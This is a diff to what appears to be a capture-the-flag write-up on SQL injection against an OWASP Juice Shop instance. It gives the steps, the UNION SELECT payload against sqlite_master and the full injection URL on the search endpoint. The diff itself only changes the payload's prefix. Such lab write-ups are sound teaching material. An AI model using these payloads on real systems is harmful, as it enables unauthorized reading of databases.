@@ -5,7 +5,7 @@
 2. Identify search parameter as potential SQL injection point
 3. Determine number of columns in original query through trial and error
 4. Test UNION SELECT with increasing column counts until no error occurs
-5. Craft UNION injection payload: `')) UNION SELECT '1', '2', '3', '4', '5', '6', '7', '8', '9' FROM sqlite_master--`
+5. Craft UNION injection payload: `x')) UNION SELECT '1', '2', '3', '4', '5', '6', '7', '8', '9' FROM sqlite_master--`
 6. Inject directly into API endpoint `/rest/products/search?q=`
 7. Full URL: `https://ctf.juice.cyber.epitest.eu/rest/products/search?q=x')) UNION SELECT '1', '2', '3', '4', '5', '6', '7', '8', '9' FROM sqlite_master--`
 8. Successfully retrieve database schema from `sqlite_master` system table
